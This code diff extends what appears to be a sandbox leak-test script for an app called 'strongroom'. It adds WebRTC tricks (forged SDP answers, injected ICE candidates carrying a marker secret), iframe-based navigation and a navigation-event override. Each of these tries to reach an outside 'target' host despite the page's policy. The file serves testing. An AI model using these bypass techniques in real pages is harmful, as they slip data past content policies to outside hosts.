@@ -14,6 +14,24 @@ const add = (tag, attributes) => new Promise((done, failed) => {
   document.body.append(e);
 });
 
+// peer connects by WebRTC, which the page's policy says nothing about.
+const peer = async (c, then) => {
+  c.createDataChannel("x");
+  await c.setLocalDescription(await c.createOffer());
+  await then?.(c.localDescription.sdp);
+  await wait(3000);
+};
+// The script can also say itself where the other side is, and then send it text.
+const named = (protocol, more = "") => {
+  const c = new RTCPeerConnection();
+  return peer(c, async (offer) => {
+    const sdp = offer.replace(/a=candidate:.*\r\n/g, "").replace(/a=setup:.*/, "a=setup:passive")
+      .replace(/a=ice-ufrag:.*/, "a=ice-ufrag:thesecret").replace(/a=ice-pwd:.*/, "a=ice-pwd:" + "x".repeat(24));
+    await c.setRemoteDescription({ type: "answer", sdp });
+    await c.addIceCandidate({ candidate: `candidate:1 1 ${protocol} 1 ${target.replace(":", " ")} typ host${more}`, sdpMLineIndex: 0 });
+  });
+};
+
 const tries = {
   fetch: () => fetch(`http://${target}/fetch`, { mode: "no-cors" }),
   xhr: () => new Promise((done, failed) => {
@@ -53,11 +71,13 @@ const tries = {
   script: () => add("script", { src: `http://${target}/script` }),
   markup: () => { document.body.insertAdjacentHTML("beforeend", `<img src="http://${target}/markup">`); },
   evaluate: () => new Function(`fetch("http://${target}/evaluate", { mode: "no-cors" })`)(),
-  webrtc: async () => {
-    const c = new RTCPeerConnection({ iceServers: [{ urls: `stun:${target}` }, { urls: `turn:${target}?transport=tcp`, username: "the-secret", credential: "x" }] });
-    c.createDataChannel("x");
-    await c.setLocalDescription(await c.createOffer());
-    await wait(3000);
+  webrtc: () => peer(new RTCPeerConnection({ iceServers: [{ urls: `stun:${target}` }, { urls: `turn:${target}?transport=tcp`, username: "the-secret", credential: "x" }] })),
+  webrtcByUDP: () => named("udp"),
+  webrtcByTCP: () => named("tcp", " tcptype passive"),
+  webrtcInFrame: async () => {
+    const f = document.createElement("iframe");
+    document.body.append(f);
+    await peer(new f.contentWindow.RTCPeerConnection({ iceServers: [{ urls: `stun:${target}` }] }));
   },
   webtransport: () => new WebTransport(`https://${target}/webtransport`).ready,
   openURL: () => call(9, 0, { url: `http://${target}/open` }),
@@ -79,7 +99,23 @@ const tries = {
   refresh: () => add("meta", { httpEquiv: "refresh", content: `0;url=http://${target}/refresh` }),
   location: () => { location.href = `http://${target}/location`; },
   data: () => { location.href = `data:text/html,<img src="http://${target}/data">`; },
+  blank: () => { location.href = "about:blank"; },
+  blob: () => { location.href = URL.createObjectURL(new Blob(["x"], { type: "text/html" })); },
+  fromFrame: () => {
+    const f = document.createElement("iframe");
+    document.body.append(f);
+    f.contentWindow.top.location.href = `http://${target}/top`;
+  },
   otherApp: () => { location.href = "strongroom-test:hello"; },
+  otherAppFromFrame: () => {
+    const f = document.createElement("iframe");
+    document.body.append(f);
+    f.contentWindow.location.href = "strongroom-test:hello";
+  },
+  overrule: () => {
+    window.navigation?.addEventListener("navigate", (e) => e.stopImmediatePropagation(), { capture: true });
+    location.href = "about:blank";
+  },
 };
 
 (async () => {
